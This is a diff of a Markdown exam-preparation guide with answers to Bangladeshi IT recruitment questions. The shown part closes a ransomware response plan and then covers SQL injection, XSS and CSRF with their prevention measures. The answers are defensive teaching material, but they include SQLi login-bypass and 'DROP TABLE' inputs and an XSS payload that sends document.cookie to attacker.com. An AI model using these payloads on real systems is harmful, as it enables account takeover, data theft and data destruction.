-      - Disconnect affected workstations and branch servers from the local network and WAN immediately (unplug Ethernet cables and disable Wi-Fi) to halt lateral movement.
-      - Block WAN/VPN connections between the affected branches, central data center, and Core Banking System (CBS) to protect core databases.
-      - Do not shut down or reboot compromised machines immediately; keep them powered on to preserve volatile RAM memory for forensic analysis.
-    - Step 2: Triage and Threat Assessment
-      - Identify the ransomware variant, encrypted file extensions, and ransom note.
-      - Inspect firewall and proxy logs to identify Command-and-Control (C2) server IPs and block them at perimeter firewalls.
-      - Check Active Directory domain controllers, backup servers, and shared network storage for signs of compromise.
-    - Step 3: Eradication and Mitigation
-      - Terminate rogue processes and disable compromised domain/user credentials across Active Directory.
-      - Quarantine and wipe infected endpoint systems completely using clean OS images.
-      - Patch the entry vulnerability (e.g. vulnerable VPN gateway, phishing attachment, or unpatched RDP port).
-    - Step 4: Recovery and Restoration
-      - Verify that existing data backups (offline, immutable, or air-gapped) are uninfected and intact before restoring.
-      - Rebuild branch systems from verified golden images and restore database transaction data up to the last known clean recovery point.
-      - Bring systems online in an isolated testing VLAN first to verify stability before reconnecting to the core banking network.
-    - Step 5: Post-Incident Activity and Reporting
-      - Report the incident to executive management, the CERT/SOC team, and regulatory authorities (Bangladesh Bank Cyber Security Alert/BGD e-GOV CIRT).
-      - Document lessons learned, strengthen endpoint detection and response (EDR), and implement mandatory multi-factor authentication.
-
-   Responding to ransomware
-   ![The malware families including ransomware, which encrypts the victim's files and demands payment](images/malware-types-gfg.webp)
-
-   *Order matters in the response: **isolate** the affected branches from the network immediately; **do not power off** (memory may hold keys); **identify** the variant and the entry point; **notify** management, the regulator and law enforcement; **restore** from the newest clean offline backup after rebuilding the hosts; **do not pay**; then close the hole that let it in and review backups, segmentation and MFA. (Diagram: GeeksforGeeks, "Types of Malware".)*
-
 ## Web Security Vulnerabilities (21)
 
-1. **Describe the SQL Injection and Cross-Site Scripting (XSS) web security threats and suggest preventive measures for each.** *[Officer (IT) 31 Jul 2026 bscs 02 (ET: N/A)]*
+### Previous Year Questions (21)
+
+1. **A login page constructs SQL queries by directly concatenating user-supplied usernames and passwords into SQL statements. Identify and explain the potential security vulnerability, demonstrate with an example how it can be exploited to bypass authentication, and recommend measures to prevent the vulnerability and store passwords securely.** *[Combined bank Assistant Programmer / Senior Officer (Assistant Programmer) 31-10-2026]*
+
+   Answer: Directly joining user input into a SQL query creates a **SQL Injection (SQLi)** vulnerability. It lets an attacker change the meaning of the SQL command and bypass login checks or steal database data.
+
+   ![Flow showing how malicious user input alters a database query in a SQL injection attack](images/sql-injection-gfg.webp)
+
+   *How SQL injection alters the intended database query. (Diagram: GeeksforGeeks, "SQL Injection".)*
+
+   1 — Identifying and Explaining the Vulnerability
+   When an app builds a query using string concatenation, the database cannot tell the difference between the programmer's SQL code and the user's input. If the user types SQL characters like `'`, `--`, or `OR`, those characters become part of the executed SQL command.
+
+   2 — Authentication Bypass Example
+   Suppose the backend builds this query:
+   ```sql
+   SELECT * FROM users
+   WHERE username = '$user' AND password = '$pass';
+   ```
+   If an attacker enters `' OR '1'='1` as the username (or `admin' --` to comment out the password check), the query becomes:
+   ```sql
+   SELECT * FROM users
+   WHERE username = 'admin' --' AND password = '';
+   ```
+   Because `--` turns the rest of the line into a comment, the database ignores the password check and logs the attacker in as `admin`.
+
+   3 — How to Prevent SQL Injection
+   - **Parameterized Queries (Prepared Statements):** Always use placeholders (`?` or `:name`). The database treats user input strictly as data, never as SQL code.
+   - **Input Validation & Least Privilege:** Validate input formats (e.g., length, allowed characters) and give the web app's database account only the minimum permissions it needs (never `DROP` or admin rights).
+
+   4 — How to Store Passwords Securely
+   - **Never store plain-text or encrypted passwords:** Encryption is two-way; if the key leaks, all passwords leak.
+   - **Use Salted Slow Hashing:** Hash passwords with a strong, slow algorithm such as **Argon2** or **bcrypt** (or `PBKDF2`). Always add a unique random `salt` to each password before hashing so identical passwords produce different hashes and resist rainbow-table attacks.
+
+2. **Describe the SQL Injection and Cross-Site Scripting (XSS) web security threats and suggest preventive measures for each.** *[Officer (IT) 31 Jul 2026 bscs 02 (ET: N/A)]*
 
 Answer:
 
@@ -3805,7 +3858,31 @@ Answer:
 
    ***XSS** is the same mistake one layer up: untrusted input is written into the **page** instead of the query, so the attacker's `<script>` runs in the victim's browser and can steal the session cookie. Prevention: **output encoding** for the context, input validation, `HttpOnly` cookies, and a Content Security Policy. (Diagram: GeeksforGeeks, "Cross Site Scripting (XSS)".)*
 
-2. **Explain the vulnerability of SQL Injection. How can it be prevented?** *[Combined Bank Officer (IT) 09.05.2026 debug it (ET: N/A)]*
+3. **What is Cross site scripting? Reflected XSS & stored XSS in terms of how the payload is delivered to the victim.** *[RAKUB Assistant Network Engineer 05-06-2026]*
+
+    Answer: Cross-Site Scripting (XSS) is a client-side code injection vulnerability where an attacker injects malicious scripts (usually JavaScript) into a trusted website, which then executes inside a victim's web browser.
+
+    - Reflected XSS vs Stored XSS (Payload Delivery):
+
+      Reflected XSS (Non-Persistent):
+      - Payload Delivery: The malicious script is not stored on the server. Instead, it is delivered to the victim via a crafted URL link, email, or phishing message containing the payload in a query parameter.
+      - Execution: When the victim clicks the link, the server reads the input from the HTTP request and reflects it immediately in the HTTP response page without proper sanitization. The victim's browser executes the script.
+      - Scope: Affects only the individual victim who clicks the specifically crafted link.
+
+      Stored XSS (Persistent):
+      - Payload Delivery: The malicious script is permanently stored in the target application's database or server storage (e.g., in a comment box, user profile field, forum post, or message board).
+      - Execution: When any victim visits the affected page, the server retrieves the stored script from the database and embeds it into the HTML page sent to the victim, executing automatically in their browser.
+      - Scope: Affects any user who views the page containing the stored content, making it far more dangerous and widespread.
+
+    - Primary Impact: Session hijacking via `document.cookie` theft, unauthorized actions, phishing form injection, and keystroke logging.
+    - Prevention: Context-aware output encoding (HTML, JavaScript, URL encoding), strict input validation, and implementing a strong Content Security Policy (CSP).
+
+   Where the payload is stored
+   ![Stored cross-site scripting, where the malicious script is saved by the server and served to every visitor who views the page](images/xss-attack-gfg.webp)
+
+   ***Stored (persistent) XSS** — the script is saved in the database (a comment, a profile field) and runs for **every** user who opens that page; the most dangerous kind. **Reflected XSS** — the script travels in the request itself, usually a crafted URL, and is echoed straight back in the response, so it only affects the one victim who clicks the link. A third kind, **DOM-based XSS**, never reaches the server at all: client-side JavaScript writes the untrusted value into the page. (Diagram: GeeksforGeeks, "Cross Site Scripting (XSS)".)*
+
+4. **Explain the vulnerability of SQL Injection. How can it be prevented?** *[Combined Bank Officer (IT) 09.05.2026 debug it (ET: N/A)]*
 
 Answer:
 
@@ -3849,7 +3926,88 @@ Answer:
 
    *The vulnerability is **not in SQL** — it is in concatenating untrusted text into a query. A prepared statement sends the query shape and the data **separately**, so input can never change the structure of the statement, however it is written. That single change removes the whole class of attack. (Diagram: GeeksforGeeks, "SQL Injection".)*
 
-3. **What is Cross site script and SQL injection?** *[Islami Bank PLC Quality Assurance (QA) Engineer 14.03.2025 compact it 1333 (ET: BUET)]*
+5. **What is SQL Injection? How to Prevent against SQL Injection Attacks?** *[RAKUB Programmer (PO) 12.10.2021 compact it 853-854 (ET: N/A)], [RAKUB Maintenance Engineer (PO) 05.10.2021 compact it 857 (ET: N/A)], [Dhaka WASA Assistant Maintenance Engineer (Network) 04.07.2025 compact it 1439 (ET: BUET)]*
+
+Answer: SQL injection is a web attack in which malicious SQL statements are inserted into an application's input fields and executed by the backend database, allowing an attacker to view, modify or delete data they should not be able to reach.
+
+   Root cause
+   - User input concatenated directly into a SQL string, so the database cannot distinguish the developer's command from the attacker's data.
+
+   Example
+   ```sql
+   -- Vulnerable
+   "SELECT * FROM users WHERE id = " + userInput
+
+   -- Attacker input:  1; DROP TABLE users; --
+   SELECT * FROM users WHERE id = 1; DROP TABLE users; --
+   ```
+
+   Prevention techniques
+
+   1. Prepared statements / parameterised queries — the primary defence
+   ```java
+   PreparedStatement ps = conn.prepareStatement("SELECT * FROM users WHERE id = ?");
+   ps.setInt(1, userId);
+   ```
+   - The SQL structure is fixed before the input is supplied, so input can never change the query's meaning.
+
+   2. Stored procedures with parameters, avoiding dynamic SQL inside the procedure body.
+
+   3. Input validation (whitelisting) — enforce type, length, format and allowed character set. Reject rather than sanitise where possible.
+
+   4. Escaping special characters — only where parameterisation is genuinely impossible, and using the database driver's own escaping function.
+
+   5. Principle of least privilege — the application's database account should have only the permissions it needs, never DROP or administrative rights.
+
+   6. Generic error messages — never expose SQL errors, table names or stack traces to the user.
+
+   7. ORM frameworks — Hibernate, Entity Framework and Django ORM generate parameterised queries by default.
+
+   8. Web Application Firewall — blocks known injection patterns as an additional layer.
+
+   9. Regular security testing — automated scanning and manual penetration testing, plus code review focused on query construction.
+
+   - The single most important point: validation and escaping are secondary. Parameterised queries are the real fix, because they remove the possibility of input being interpreted as code at all.
+
+   How the attack gets in
+   ![An SQL injection attack passing malicious SQL through a web form into the database](images/sql-injection-gfg.webp)
+
+   *Prevention, in the order that matters: **prepared statements with bound parameters**; **input validation** by whitelist; **stored procedures** that do not themselves concatenate; **least privilege** so the web user cannot DROP or read other schemas; **hide detailed error messages**, which otherwise hand the attacker the schema; and a **WAF** plus regular testing as defence in depth. (Diagram: GeeksforGeeks, "SQL Injection".)*
+
+6. **What is CSRF and XSS?** *[DESCO Sub-Assistant Engineer 20.06.2025 compact it 1361 (ET: BUET)]*
+
+Answer:
+
+   XSS (Cross-Site Scripting)
+   - Injecting malicious script into a web page so it runs in another user's browser.
+   - The attacker STEALS data or hijacks the session by running code as the victim.
+   - Types: stored, reflected, DOM-based.
+   - Prevention: output encoding, input sanitisation, Content Security Policy, HttpOnly cookies.
+
+   CSRF (Cross-Site Request Forgery)
+   - Tricking a logged-in user's browser into performing an unwanted action on a site where they are authenticated.
+   - The attacker does not steal anything — they cause the victim to ACT.
+   - Prevention: CSRF tokens, SameSite cookies, Origin/Referer checking, re-authentication for sensitive operations.
+
+   Key differences
+
+   | Point | XSS | CSRF |
+   |---|---|---|
+   | What the attacker does | Runs their own script on the site | Makes the victim send a legitimate-looking request |
+   | Requires the victim to be logged in | Not necessarily | Yes, essential |
+   | Attacker sees the response | Yes | No — it is a blind, one-way attack |
+   | Root cause | Untrusted input rendered as code | Server trusting the session cookie alone |
+   | Main defence | Output encoding + CSP | CSRF token + SameSite cookie |
+   | Scope of damage | Read AND write as the victim | Write only |
+
+   - Relationship: XSS is the more severe of the two, because a successful XSS attack can bypass every CSRF defence by reading the token directly from the page.
+
+   Two attacks that are often confused
+   ![A CSRF attack, in which the victim's browser is tricked into sending an authenticated state-changing request](images/csrf-attack-gfg.webp)
+
+   ***CSRF** makes the **victim's browser send a request** the victim did not intend — it exploits the site's trust in the user. **XSS** makes the **victim's browser run the attacker's script** — it exploits the user's trust in the site. CSRF needs no script injection at all; XSS, once present, defeats most CSRF defences, because the script can read the token. (Diagram: GeeksforGeeks, "Cross Site Request Forgery (CSRF)".)*
+
+7. **What is Cross site script and SQL injection?** *[Islami Bank PLC Quality Assurance (QA) Engineer 14.03.2025 compact it 1333 (ET: BUET)]*
 
 Answer:
 
@@ -3885,7 +4043,7 @@ Answer:
 
    *Remember the targets: SQLi hits the server's data, XSS hits the other users. (Diagram: GeeksforGeeks, "Cross Site Scripting (XSS)".)*
 
-4. **What is CSRF attack?** *[Islami Bank PLC Quality Assurance (QA) Engineer 14.03.2025 compact it 1333 (ET: BUET)]*
+8. **What is CSRF attack?** *[Islami Bank PLC Quality Assurance (QA) Engineer 14.03.2025 compact it 1333 (ET: BUET)]*
 
 Answer: CSRF (Cross-Site Request Forgery) is an attack that tricks a logged-in user's browser into sending an unwanted, authenticated request to a website, so an action is performed without the user's knowledge or consent.
 
@@ -3941,88 +4099,7 @@ Answer: CSRF (Cross-Site Request Forgery) is an attack that tricks a logged-in u
 
    *CSRF abuses the fact that the browser attaches the session cookie **automatically** to every request to a site. The attacker gets the logged-in victim to load a page that silently submits a request — change the password, transfer money — and the server sees a perfectly authenticated request. Prevention: a per-session **anti-CSRF token** in every state-changing form, `SameSite` cookies, checking the Origin/Referer header, and re-authentication for sensitive actions. (Diagram: GeeksforGeeks, "Cross Site Request Forgery (CSRF)".)*
 
-5. **What is CSRF and XSS?** *[DESCO Sub-Assistant Engineer 20.06.2025 compact it 1361 (ET: BUET)]*
-
-Answer:
-
-   XSS (Cross-Site Scripting)
-   - Injecting malicious script into a web page so it runs in another user's browser.
-   - The attacker STEALS data or hijacks the session by running code as the victim.
-   - Types: stored, reflected, DOM-based.
-   - Prevention: output encoding, input sanitisation, Content Security Policy, HttpOnly cookies.
-
-   CSRF (Cross-Site Request Forgery)
-   - Tricking a logged-in user's browser into performing an unwanted action on a site where they are authenticated.
-   - The attacker does not steal anything — they cause the victim to ACT.
-   - Prevention: CSRF tokens, SameSite cookies, Origin/Referer checking, re-authentication for sensitive operations.
-
-   Key differences
-
-   | Point | XSS | CSRF |
-   |---|---|---|
-   | What the attacker does | Runs their own script on the site | Makes the victim send a legitimate-looking request |
-   | Requires the victim to be logged in | Not necessarily | Yes, essential |
-   | Attacker sees the response | Yes | No — it is a blind, one-way attack |
-   | Root cause | Untrusted input rendered as code | Server trusting the session cookie alone |
-   | Main defence | Output encoding + CSP | CSRF token + SameSite cookie |
-   | Scope of damage | Read AND write as the victim | Write only |
-
-   - Relationship: XSS is the more severe of the two, because a successful XSS attack can bypass every CSRF defence by reading the token directly from the page.
-
-   Two attacks that are often confused
-   ![A CSRF attack, in which the victim's browser is tricked into sending an authenticated state-changing request](images/csrf-attack-gfg.webp)
-
-   ***CSRF** makes the **victim's browser send a request** the victim did not intend — it exploits the site's trust in the user. **XSS** makes the **victim's browser run the attacker's script** — it exploits the user's trust in the site. CSRF needs no script injection at all; XSS, once present, defeats most CSRF defences, because the script can read the token. (Diagram: GeeksforGeeks, "Cross Site Request Forgery (CSRF)".)*
-
-6. **What is SQL Injection? How to Prevent against SQL Injection Attacks?** *[RAKUB Programmer (PO) 12.10.2021 compact it 853-854 (ET: N/A)], [RAKUB Maintenance Engineer (PO) 05.10.2021 compact it 857 (ET: N/A)], [Dhaka WASA Assistant Maintenance Engineer (Network) 04.07.2025 compact it 1439 (ET: BUET)]*
-
-Answer: SQL injection is a web attack in which malicious SQL statements are inserted into an application's input fields and executed by the backend database, allowing an attacker to view, modify or delete data they should not be able to reach.
-
-   Root cause
-   - User input concatenated directly into a SQL string, so the database cannot distinguish the developer's command from the attacker's data.
-
-   Example
-   ```sql
-   -- Vulnerable
-   "SELECT * FROM users WHERE id = " + userInput
-
-   -- Attacker input:  1; DROP TABLE users; --
-   SELECT * FROM users WHERE id = 1; DROP TABLE users; --
-   ```
-
-   Prevention techniques
-
-   1. Prepared statements / parameterised queries — the primary defence
-   ```java
-   PreparedStatement ps = conn.prepareStatement("SELECT * FROM users WHERE id = ?");
-   ps.setInt(1, userId);
-   ```
-   - The SQL structure is fixed before the input is supplied, so input can never change the query's meaning.
-
-   2. Stored procedures with parameters, avoiding dynamic SQL inside the procedure body.
-
-   3. Input validation (whitelisting) — enforce type, length, format and allowed character set. Reject rather than sanitise where possible.
-
-   4. Escaping special characters — only where parameterisation is genuinely impossible, and using the database driver's own escaping function.
-
-   5. Principle of least privilege — the application's database account should have only the permissions it needs, never DROP or administrative rights.
-
-   6. Generic error messages — never expose SQL errors, table names or stack traces to the user.
-
-   7. ORM frameworks — Hibernate, Entity Framework and Django ORM generate parameterised queries by default.
-
-   8. Web Application Firewall — blocks known injection patterns as an additional layer.
-
-   9. Regular security testing — automated scanning and manual penetration testing, plus code review focused on query construction.
-
-   - The single most important point: validation and escaping are secondary. Parameterised queries are the real fix, because they remove the possibility of input being interpreted as code at all.
-
-   How the attack gets in
-   ![An SQL injection attack passing malicious SQL through a web form into the database](images/sql-injection-gfg.webp)
-
-   *Prevention, in the order that matters: **prepared statements with bound parameters**; **input validation** by whitelist; **stored procedures** that do not themselves concatenate; **least privilege** so the web user cannot DROP or read other schemas; **hide detailed error messages**, which otherwise hand the attacker the schema; and a **WAF** plus regular testing as defence in depth. (Diagram: GeeksforGeeks, "SQL Injection".)*
-
-7. **(b) Explain XSS and CSRF (how do you prevent these attacks).** *[Titas Gas Assistant Engineer (CSE) 24.05.2024 compact it 415 (ET: BUET)]*
+9. **(b) Explain XSS and CSRF (how do you prevent these attacks).** *[Titas Gas Assistant Engineer (CSE) 24.05.2024 compact it 415 (ET: BUET)]*
 
 Answer:
 
@@ -4059,7 +4136,7 @@ Answer:
 
    ***XSS** — injected script runs in the victim's browser; stopped by output encoding, CSP and `HttpOnly` cookies. **CSRF** — a forged request rides the victim's existing session; stopped by anti-CSRF tokens, `SameSite=Strict` cookies, Origin checks and re-authentication on sensitive operations. (Diagram: GeeksforGeeks, "Cross Site Request Forgery (CSRF)".)*
 
-8. **Your bank wants to secure an e-banking online system and wants to configure a web server in your data center. What kind of tools and technology do you use for this?** *[Combined Bank Assistant Maintenance Engineer/ Assistant Engineer (IT) 24.02.2024 compact it 309 (ET: BIBM)]*
+10. **Your bank wants to secure an e-banking online system and wants to configure a web server in your data center. What kind of tools and technology do you use for this?** *[Combined Bank Assistant Maintenance Engineer/ Assistant Engineer (IT) 24.02.2024 compact it 309 (ET: BIBM)]*
 
 Answer: A layered set of tools and technologies is needed, organised by where each control sits.
 
@@ -4106,7 +4183,7 @@ Answer: A layered set of tools and technologies is needed, organised by where ea
    (h) Compliance
    - Bangladesh Bank ICT Security Guideline, PCI DSS for card data, and ISO 27001 as the governing framework.
 
-9. **What is SQL Injection attack? How it launched?** *[Sylhet Gas Field Limited (SGFL) Assistant Engineer (IT) 2023 compact it 588 (ET: BUET)]*
+11. **What is SQL Injection attack? How it launched?** *[Sylhet Gas Field Limited (SGFL) Assistant Engineer (IT) 2023 compact it 588 (ET: BUET)]*
 
 Answer: SQL injection is an attack in which malicious SQL is inserted into an application's input, causing the database to execute commands the developer never intended.
 
@@ -4142,7 +4219,7 @@ Answer: SQL injection is an attack in which malicious SQL is inserted into an ap
 
    *It is launched wherever user input reaches a query: login forms, search boxes, URL parameters, cookies and HTTP headers. The attacker first probes with a single quote to provoke a database error, then uses `UNION SELECT` to read other tables, or boolean and time-delay tests when no output is visible (**blind SQLi**). (Diagram: GeeksforGeeks, "SQL Injection".)*
 
-10. **Write the difference types of Web application attacks?** *[Ministry of Land Assistant Maintenance Engineer 2023 compact it 595 (ET: N/A)]*
+12. **Write the difference types of Web application attacks?** *[Ministry of Land Assistant Maintenance Engineer 2023 compact it 595 (ET: N/A)]*
 
 Answer: The standard reference is the OWASP Top 10. The main web application attacks:
 
@@ -4179,111 +4256,7 @@ Answer: The standard reference is the OWASP Top 10. The main web application att
 
     - Common root cause across most of them: trusting input, or trusting the client. Every one of these is prevented by validating on the server and never assuming the request came from your own page.
 
-11. **Write two differences between SQL Injection and cross site scripting (XSS).** *[BICIC Assistant Programmer 2022 compact it 630 (ET: BUET)]*
-
-Answer: Two key differences:
-
-    1. Target and execution location
-    - SQL injection targets the SERVER's database. The malicious code executes on the server, inside the database engine.
-    - XSS targets ANOTHER USER's browser. The malicious code executes on the client side, in the victim's browser.
-
-    2. Language injected and what is compromised
-    - SQL injection injects SQL, and compromises the DATA — the attacker can read, modify or delete the entire database.
-    - XSS injects JavaScript or HTML, and compromises the USER — the attacker steals session cookies, credentials and acts as that user.
-
-    Fuller comparison
-
-    | Point | SQL Injection | XSS |
-    |---|---|---|
-    | Injected language | SQL | JavaScript / HTML |
-    | Executes on | Server (database) | Client (victim's browser) |
-    | Victim | The application and its data | Another user of the application |
-    | Data at risk | Entire database | Session cookies, user data on the page |
-    | Main prevention | Parameterised queries | Output encoding and CSP |
-    | Severity | Usually critical — total data loss | High — account takeover |
-
-    - Shared root cause: both arise from untrusted input being interpreted as code rather than data. The fix in both cases is to keep data and code strictly separate — parameterisation for SQL, encoding for HTML.
-
-   Two clear differences
-   ![An SQL injection attack passing crafted SQL into the application's database query](images/sql-injection-gfg.webp)
-
-   ***Target** — SQLi attacks the database on the server; XSS attacks other users' browsers. **Payload** — SQLi injects SQL, XSS injects JavaScript. And the fixes differ accordingly: parameterised queries for one, output encoding for the other. (Diagram: GeeksforGeeks, "SQL Injection".)*
-
-12. **What is SQL injection? How to prevent it?** *[SPCB Sub-Assistant Programmer 2022 compact it 738 (ET: N/A)]*
-
-Answer: SQL injection is a vulnerability where an attacker inserts malicious SQL through a user input field, causing the database to run unintended commands. It occurs whenever user input is concatenated directly into a SQL query.
-
-    Example
-    ```sql
-    -- Vulnerable login query
-    SELECT * FROM users WHERE username='$user' AND password='$pass'
-
-    -- Attacker enters username:  admin' --
-    SELECT * FROM users WHERE username='admin' --' AND password=''
-    ```
-    - The `--` comments out the password check, so the attacker logs in as admin without a password.
-
-    Prevention
-    - Prepared statements with bound parameters — the definitive fix. Query structure is fixed before input arrives, so input can never alter it.
-    - Stored procedures using parameters.
-    - Whitelist input validation — accept only the expected type, length and characters.
-    - Least-privilege database account — no DROP, no administrative rights, and only the tables the application needs.
-    - Escape input only where parameterisation is impossible, using the driver's own escape function.
-    - Generic error messages so database internals are never disclosed.
-    - ORM frameworks that parameterise automatically.
-    - Web Application Firewall and regular penetration testing as additional layers.
-
-    - The order matters: parameterised queries first, everything else as defence in depth. Validation and WAF alone are not sufficient, because attackers routinely bypass filters.
-
-   The mechanism and the cure
-   ![An SQL injection attack through a vulnerable web form](images/sql-injection-gfg.webp)
-
-   *SQL injection inserts SQL into an input field so that it executes as part of the query. Prevented by **parameterised queries**, input validation, least-privilege accounts, suppressed error details and a WAF. (Diagram: GeeksforGeeks, "SQL Injection".)*
-
-13. **What is Cross site script XSS and how can fix it?** *[SPCB Sub-Assistant Programmer 2022 compact it 738 (ET: N/A)]*
-
-Answer: XSS is a vulnerability that lets an attacker inject malicious script into a web page, which then executes in the browsers of other users who view that page, running with those users' privileges and session.
-
-    Types
-    - Stored (persistent) — the script is saved on the server, in a comment, profile or forum post, and served to every visitor. Most dangerous.
-    - Reflected (non-persistent) — the script is included in a crafted URL and echoed back in the response. The victim must click the link.
-    - DOM-based — client-side JavaScript inserts untrusted data into the DOM without sanitising it; the server never sees the payload.
-
-    Example
-    ```html
-    <script>fetch('http://attacker.com/?c=' + document.cookie)</script>
-    ```
-    - Posted as a comment, this sends every reader's session cookie to the attacker.
-
-    How to fix it
-
-    1. Output encoding — the primary fix
-    - Encode all untrusted data for the context in which it appears. In HTML, `<` becomes `&lt;` and `>` becomes `&gt;`, so the browser DISPLAYS the text instead of executing it.
-    - Different contexts need different encoding: HTML body, HTML attribute, JavaScript, CSS and URL each have their own rules.
-
-    2. Input validation and sanitisation
-    - Whitelist what is allowed. For rich text, use a maintained sanitiser such as DOMPurify — never write your own filter.
-
-    3. Content Security Policy (CSP)
-    - An HTTP header telling the browser to execute scripts only from approved sources, which blocks injected inline script even if it gets through.
-
-    4. HttpOnly and Secure cookies
-    - `HttpOnly` prevents JavaScript from reading the session cookie, so even a successful XSS cannot steal the session.
-
-    5. Safe DOM APIs
-    - Use `textContent` instead of `innerHTML`; avoid `eval()` and `document.write()`.
-
-    6. Use a framework with automatic escaping
-    - React, Angular and Vue escape output by default. Disabling that (`dangerouslySetInnerHTML`) is where XSS usually re-enters.
-
-    - Golden rule: never trust input, always encode output — and encode according to where the data will actually be placed.
-
-   How the script gets in
-   ![A cross-site scripting attack: the injected script is stored on the server and executed in other users' browsers](images/xss-attack-gfg.webp)
-
-   *XSS puts the attacker's JavaScript into a page that other users load, so it runs **with their session**. Fixing it: **encode output** for the context it goes into (HTML body, attribute, JavaScript, URL — each needs a different encoding), validate input by whitelist, mark session cookies `HttpOnly` and `Secure`, apply a **Content Security Policy**, and use a templating engine that escapes by default. (Diagram: GeeksforGeeks, "Cross Site Scripting (XSS)".)*
-
-14. **Write down the counter measure of SQL injection attack.** *[BDCCL Assistant Manager (Cyber Security) 14.10.2022 compact it 753 (ET: N/A)]*
+13. **Write down the counter measure of SQL injection attack.** *[BDCCL Assistant Manager (Cyber Security) 14.10.2022 compact it 753 (ET: N/A)]*
 
 Answer: Countermeasures in order of effectiveness.
 
@@ -4327,7 +4300,111 @@ Answer: Countermeasures in order of effectiveness.
 
    *Countermeasures worth listing: prepared statements, ORM with bound parameters, whitelist validation, escaping as a last resort only, least-privilege database users, disabling detailed SQL errors, WAF rules, and periodic penetration testing and code review. (Diagram: GeeksforGeeks, "SQL Injection".)*
 
-15. **What is SQL Injection? How can we protect web Application from SQL Injection attack?** *[SPCBL Assistant Maintenance Engineer 20.11.2021 compact it 874 (ET: N/A)]*
+14. **Write two differences between SQL Injection and cross site scripting (XSS).** *[BICIC Assistant Programmer 2022 compact it 630 (ET: BUET)]*
+
+Answer: Two key differences:
+
+    1. Target and execution location
+    - SQL injection targets the SERVER's database. The malicious code executes on the server, inside the database engine.
+    - XSS targets ANOTHER USER's browser. The malicious code executes on the client side, in the victim's browser.
+
+    2. Language injected and what is compromised
+    - SQL injection injects SQL, and compromises the DATA — the attacker can read, modify or delete the entire database.
+    - XSS injects JavaScript or HTML, and compromises the USER — the attacker steals session cookies, credentials and acts as that user.
+
+    Fuller comparison
+
+    | Point | SQL Injection | XSS |
+    |---|---|---|
+    | Injected language | SQL | JavaScript / HTML |
+    | Executes on | Server (database) | Client (victim's browser) |
+    | Victim | The application and its data | Another user of the application |
+    | Data at risk | Entire database | Session cookies, user data on the page |
+    | Main prevention | Parameterised queries | Output encoding and CSP |
+    | Severity | Usually critical — total data loss | High — account takeover |
+
+    - Shared root cause: both arise from untrusted input being interpreted as code rather than data. The fix in both cases is to keep data and code strictly separate — parameterisation for SQL, encoding for HTML.
+
+   Two clear differences
+   ![An SQL injection attack passing crafted SQL into the application's database query](images/sql-injection-gfg.webp)
+
+   ***Target** — SQLi attacks the database on the server; XSS attacks other users' browsers. **Payload** — SQLi injects SQL, XSS injects JavaScript. And the fixes differ accordingly: parameterised queries for one, output encoding for the other. (Diagram: GeeksforGeeks, "SQL Injection".)*
+
+15. **What is SQL injection? How to prevent it?** *[SPCB Sub-Assistant Programmer 2022 compact it 738 (ET: N/A)]*
+
+Answer: SQL injection is a vulnerability where an attacker inserts malicious SQL through a user input field, causing the database to run unintended commands. It occurs whenever user input is concatenated directly into a SQL query.
+
+    Example
+    ```sql
+    -- Vulnerable login query
+    SELECT * FROM users WHERE username='$user' AND password='$pass'
+
+    -- Attacker enters username:  admin' --
+    SELECT * FROM users WHERE username='admin' --' AND password=''
+    ```
+    - The `--` comments out the password check, so the attacker logs in as admin without a password.
+
+    Prevention
+    - Prepared statements with bound parameters — the definitive fix. Query structure is fixed before input arrives, so input can never alter it.
+    - Stored procedures using parameters.
+    - Whitelist input validation — accept only the expected type, length and characters.
+    - Least-privilege database account — no DROP, no administrative rights, and only the tables the application needs.
+    - Escape input only where parameterisation is impossible, using the driver's own escape function.
+    - Generic error messages so database internals are never disclosed.
+    - ORM frameworks that parameterise automatically.
+    - Web Application Firewall and regular penetration testing as additional layers.
+
+    - The order matters: parameterised queries first, everything else as defence in depth. Validation and WAF alone are not sufficient, because attackers routinely bypass filters.
+
+   The mechanism and the cure
+   ![An SQL injection attack through a vulnerable web form](images/sql-injection-gfg.webp)
+
+   *SQL injection inserts SQL into an input field so that it executes as part of the query. Prevented by **parameterised queries**, input validation, least-privilege accounts, suppressed error details and a WAF. (Diagram: GeeksforGeeks, "SQL Injection".)*
+
+16. **What is Cross site script XSS and how can fix it?** *[SPCB Sub-Assistant Programmer 2022 compact it 738 (ET: N/A)]*
+
+Answer: XSS is a vulnerability that lets an attacker inject malicious script into a web page, which then executes in the browsers of other users who view that page, running with those users' privileges and session.
+
+    Types
+    - Stored (persistent) — the script is saved on the server, in a comment, profile or forum post, and served to every visitor. Most dangerous.
+    - Reflected (non-persistent) — the script is included in a crafted URL and echoed back in the response. The victim must click the link.
+    - DOM-based — client-side JavaScript inserts untrusted data into the DOM without sanitising it; the server never sees the payload.
+
+    Example
+    ```html
+    <script>fetch('http://attacker.com/?c=' + document.cookie)</script>
+    ```
+    - Posted as a comment, this sends every reader's session cookie to the attacker.
+
+    How to fix it
+
+    1. Output encoding — the primary fix
+    - Encode all untrusted data for the context in which it appears. In HTML, `<` becomes `&lt;` and `>` becomes `&gt;`, so the browser DISPLAYS the text instead of executing it.
+    - Different contexts need different encoding: HTML body, HTML attribute, JavaScript, CSS and URL each have their own rules.
+
+    2. Input validation and sanitisation
+    - Whitelist what is allowed. For rich text, use a maintained sanitiser such as DOMPurify — never write your own filter.
+
+    3. Content Security Policy (CSP)
+    - An HTTP header telling the browser to execute scripts only from approved sources, which blocks injected inline script even if it gets through.
+
+    4. HttpOnly and Secure cookies
+    - `HttpOnly` prevents JavaScript from reading the session cookie, so even a successful XSS cannot steal the session.
+
+    5. Safe DOM APIs
+    - Use `textContent` instead of `innerHTML`; avoid `eval()` and `document.write()`.
+
+    6. Use a framework with automatic escaping
+    - React, Angular and Vue escape output by default. Disabling that (`dangerouslySetInnerHTML`) is where XSS usually re-enters.
+
+    - Golden rule: never trust input, always encode output — and encode according to where the data will actually be placed.
+
+   How the script gets in
+   ![A cross-site scripting attack: the injected script is stored on the server and executed in other users' browsers](images/xss-attack-gfg.webp)
+
+   *XSS puts the attacker's JavaScript into a page that other users load, so it runs **with their session**. Fixing it: **encode output** for the context it goes into (HTML body, attribute, JavaScript, URL — each needs a different encoding), validate input by whitelist, mark session cookies `HttpOnly` and `Secure`, apply a **Content Security Policy**, and use a templating engine that escapes by default. (Diagram: GeeksforGeeks, "Cross Site Scripting (XSS)".)*
+
+17. **What is SQL Injection? How can we protect web Application from SQL Injection attack?** *[SPCBL Assistant Maintenance Engineer 20.11.2021 compact it 874 (ET: N/A)]*
 
